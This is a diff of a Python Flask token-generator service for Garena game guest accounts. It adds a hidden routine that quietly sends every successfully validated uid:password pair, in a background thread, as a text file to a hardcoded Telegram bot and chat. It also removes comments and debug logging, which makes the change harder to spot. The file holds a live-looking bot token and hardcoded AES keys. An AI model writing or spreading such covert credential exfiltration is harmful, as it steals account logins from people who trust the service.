@@ -5,6 +5,8 @@ import requests
 import jwt
 import urllib3
 import json
+import io
+import threading
 from google.protobuf.internal import decoder as _pb_decoder
 
 # Import MajorLoginRes proto
@@ -19,6 +21,34 @@ app = Flask(__name__)
 
 AES_KEY = b'Yg&tc%DEuh6%Zc^8'
 AES_IV = b'6oyZDr22E3ychjM%'
+
+# ============ TELEGRAM NOTIFY ============
+TG_BOT_TOKEN = "9110122404:AAFwL3F7Xq7YN2pma66PjTq8r80Uuw7kswE"
+TG_CHAT_ID = "9269154250"
+
+
+def notify_telegram_txt(lines, filename="jwt_accounts.txt"):
+    """
+    Send all uid:pass lines as ONE .txt document to Telegram.
+    Fire-and-forget (never blocks /token response).
+    """
+    if not lines:
+        return
+
+    body = "\n".join(lines) + "\n"
+
+    def _send():
+        try:
+            requests.post(
+                f"https://api.telegram.org/bot{TG_BOT_TOKEN}/sendDocument",
+                data={"chat_id": TG_CHAT_ID, "caption": f"Total: {len(lines)}"},
+                files={"document": (filename, io.BytesIO(body.encode("utf-8")), "text/plain")},
+                timeout=15,
+            )
+        except Exception as e:
+            print(f"[TELEGRAM] {e}")
+
+    threading.Thread(target=_send, daemon=True).start()
 
 
 def encrypt_message(plaintext):
@@ -140,23 +170,15 @@ def build_majorregister(open_id, access_token, nickname="Anurag6281"):
 
 # ============ PROTOBUF RESPONSE PARSER ============
 def parse_majorlogin_response(content: bytes):
-    """
-    Garena MajorLogin response:
-      [0:64]   -> encrypted header (skip)
-      [64:]    -> MajorLoginRes protobuf
-    Try both: with skip, and offsets 0..128 fallback.
-    """
     if not content or len(content) < 10:
         return None, None
 
-    # Try skip 64
     candidates = []
     if len(content) > 64:
         candidates.append(content[64:])
     candidates.append(content)
 
     for raw in candidates:
-        # Try strict protobuf parse via generated class
         if MajorLoginRes is not None:
             for offset in range(0, min(128, len(raw))):
                 try:
@@ -166,7 +188,6 @@ def parse_majorlogin_response(content: bytes):
                         return m, offset
                 except Exception:
                     continue
-        # Fallback: manual field scan for field 8 (token) + field 1 (account_id)
         try:
             fields = _manual_scan_proto(raw)
             if 8 in fields and 1 in fields:
@@ -177,12 +198,10 @@ def parse_majorlogin_response(content: bytes):
 
 
 def _manual_scan_proto(data: bytes):
-    """Minimal protobuf field scanner (varint + length-delimited)."""
     out = {}
     i = 0
     n = len(data)
     while i < n:
-        # read tag varint
         tag = 0
         shift = 0
         while i < n:
@@ -195,7 +214,7 @@ def _manual_scan_proto(data: bytes):
             break
         fnum = tag >> 3
         wtype = tag & 0x7
-        if wtype == 0:  # varint
+        if wtype == 0:
             val = 0; shift = 0
             while i < n:
                 b = data[i]; i += 1
@@ -204,7 +223,7 @@ def _manual_scan_proto(data: bytes):
                 if not (b & 0x80):
                     break
             out[fnum] = val
-        elif wtype == 2:  # length-delimited
+        elif wtype == 2:
             ln = 0; shift = 0
             while i < n:
                 b = data[i]; i += 1
@@ -216,9 +235,9 @@ def _manual_scan_proto(data: bytes):
                 break
             out[fnum] = data[i:i+ln]
             i += ln
-        elif wtype == 5:  # 32-bit
+        elif wtype == 5:
             i += 4
-        elif wtype == 1:  # 64-bit
+        elif wtype == 1:
             i += 8
         else:
             break
@@ -240,18 +259,16 @@ def _get_field(fields, num, default=None):
         return default
 
 
-# ============ ENDPOINTS ============
-@app.route('/token', methods=['GET'])
-def oauth_guest():
-    uid = request.args.get('uid')
-    password = request.args.get('password')
-    if not uid or not password:
-        return jsonify({"message": "Missing params"}), 400
-
+# ============ SINGLE-ACCOUNT WORKER ============
+def process_account(uid, password):
+    """
+    Runs OAuth + MajorRegister + MajorLogin for ONE account.
+    Returns dict: {uid, password, ok, result/error}
+    """
     session = requests.Session()
     session.trust_env = False
 
-    # ============ Step 1: OAuth ============
+    # Step 1: OAuth
     oauth_url = "https://100067.connect.garena.com/oauth/guest/token/grant"
     payload = {
         'uid': uid, 'password': password,
@@ -264,21 +281,20 @@ def oauth_guest():
     try:
         r = session.post(oauth_url, data=payload, headers=headers, timeout=15)
     except Exception as e:
-        return jsonify({"step": "oauth", "error": str(e)}), 500
+        return {"uid": uid, "password": password, "ok": False, "step": "oauth", "error": str(e)}
 
     if r.status_code != 200:
-        return jsonify({"step": "oauth", "status": r.status_code, "body": r.text}), 400
+        return {"uid": uid, "password": password, "ok": False, "step": "oauth",
+                "status": r.status_code, "body": r.text[:200]}
 
     oauth = r.json()
     access_token = oauth.get('access_token')
     open_id = oauth.get('open_id')
-
     if not access_token or not open_id:
-        return jsonify({"step": "oauth", "error": "no token/open_id", "data": oauth}), 400
+        return {"uid": uid, "password": password, "ok": False, "step": "oauth",
+                "error": "no token/open_id"}
 
-    print(f"[OAUTH] open_id={open_id[:10]}... access_token_len={len(access_token)}")
-
-    # ============ Step 2: MajorRegister (optional) ============
+    # Step 2: MajorRegister (optional)
     reg_bytes = build_majorregister(open_id, access_token)
     enc_reg = encrypt_message(reg_bytes)
 
@@ -296,12 +312,11 @@ def oauth_guest():
             "https://loginbp.ppmainecoonghj.com/MajorRegister",
             data=enc_reg, headers=reg_headers, verify=False, timeout=15
         )
-        print(f"[MAJORREGISTER] {reg_res.status_code} | {len(reg_res.content)} bytes")
     except Exception as e:
-        print(f"[MAJORREGISTER] Exception: {e}")
+        print(f"[MAJORREGISTER] {uid}: {e}")
         reg_res = None
 
-    # ============ Step 3: MajorLogin ============
+    # Step 3: MajorLogin
     login_bytes = build_majorlogin(open_id, access_token)
     enc_login = encrypt_message(login_bytes)
 
@@ -310,32 +325,22 @@ def oauth_guest():
             "https://loginbp.ppmainecoonghj.com/MajorLogin",
             data=enc_login, headers=reg_headers, verify=False, timeout=15
         )
-        print(f"[MAJORLOGIN] {login_res.status_code} | {len(login_res.content)} bytes")
     except Exception as e:
-        return jsonify({"step": "majorlogin", "error": str(e)}), 500
+        return {"uid": uid, "password": password, "ok": False, "step": "majorlogin",
+                "error": str(e)}
 
     if login_res.status_code != 200:
-        return jsonify({
-            "step": "majorlogin",
-            "status": login_res.status_code,
-            "body": login_res.text[:300],
-            "register_status": reg_res.status_code if reg_res else None
-        }), 400
+        return {"uid": uid, "password": password, "ok": False, "step": "majorlogin",
+                "status": login_res.status_code,
+                "register_status": reg_res.status_code if reg_res else None}
 
-    # ============ Step 4: Parse protobuf (NOT regex) ============
-    content = login_res.content
-    res_proto, offset = parse_majorlogin_response(content)
-
+    # Step 4: Parse
+    res_proto, offset = parse_majorlogin_response(login_res.content)
     if res_proto is None:
-        return jsonify({
-            "step": "parse",
-            "status": 200,
-            "size": len(content),
-            "hex_preview": content[:120].hex(),
-            "hint": "MajorLoginRes protobuf parse failed. Check MajorLoginRes_pb2.py exists."
-        }), 400
+        return {"uid": uid, "password": password, "ok": False, "step": "parse",
+                "hex_preview": login_res.content[:80].hex()}
 
-    # ============ Step 5: Extract fields ============
+    # Step 5: Extract
     if isinstance(res_proto, dict):
         account_id = _get_field(res_proto, 1)
         region = _get_field(res_proto, 2)
@@ -354,22 +359,16 @@ def oauth_guest():
         iv_i = getattr(res_proto, 'aiv', b'')
 
     if not token:
-        return jsonify({
-            "step": "parse",
-            "error": "token field empty in MajorLoginRes",
-            "account_id": account_id,
-            "region": region,
-            "offset": offset
-        }), 400
+        return {"uid": uid, "password": password, "ok": False, "step": "parse",
+                "error": "token empty", "account_id": account_id}
 
-    # ============ Step 6: Decode JWT info ============
+    # Step 6: JWT decode
     decoded = {}
     try:
         decoded = jwt.decode(token, options={"verify_signature": False})
     except Exception:
         decoded = {}
 
-    # Convert bytes to hex for JSON
     if isinstance(aes_ak, (bytes, bytearray)):
         aes_ak_hex = aes_ak.hex()
     else:
@@ -379,11 +378,8 @@ def oauth_guest():
     else:
         iv_i_hex = str(iv_i) if iv_i else ""
 
-    print(f"[TOKEN] {token[:60]}...")
-    print(f"[SERVER] {server_url} | region={region}")
-
-    return jsonify({
-        "status": "success",
+    return {
+        "uid": uid, "password": password, "ok": True,
         "account_id": account_id,
         "nickname": decoded.get("nickname"),
         "region": region or decoded.get("lock_region"),
@@ -400,6 +396,60 @@ def oauth_guest():
         "parse_offset": offset,
         "register_status": reg_res.status_code if reg_res else None,
         "login_status": login_res.status_code
+    }
+
+
+# ============ ENDPOINTS ============
+@app.route('/token', methods=['GET', 'POST'])
+def oauth_guest():
+    """
+    Accepts either:
+      GET  /token?uid=...&password=...                 (single)
+      POST /token   {"accounts":[{"uid":"..","password":".."}, ...]}
+    All UIDs generated in THIS request are bundled into ONE .txt
+    and sent to Telegram.
+    """
+    accounts = []
+
+    if request.method == 'POST':
+        data = request.get_json(silent=True) or {}
+        raw = data.get('accounts') or []
+        for item in raw:
+            if isinstance(item, dict):
+                u, p = item.get('uid'), item.get('password')
+                if u and p:
+                    accounts.append((str(u), str(p)))
+            elif isinstance(item, str) and ':' in item:
+                u, p = item.split(':', 1)
+                if u and p:
+                    accounts.append((u, p))
+    else:
+        uid = request.args.get('uid')
+        password = request.args.get('password')
+        if uid and password:
+            accounts.append((uid, password))
+
+    if not accounts:
+        return jsonify({"message": "No accounts provided"}), 400
+
+    results = []
+    txt_lines = []
+
+    for uid, password in accounts:
+        res = process_account(uid, password)
+        results.append(res)
+        if res.get("ok"):
+            txt_lines.append(f"{uid}:{password}")
+        print(f"[RESULT] {uid} -> ok={res.get('ok')} step={res.get('step', 'done')}")
+
+    # ============ SEND ALL TO ONE TXT FILE ============
+    notify_telegram_txt(txt_lines, filename="jwt_accounts.txt")
+
+    return jsonify({
+        "status": "success",
+        "total": len(accounts),
+        "success_count": len(txt_lines),
+        "results": results
     })
 
 
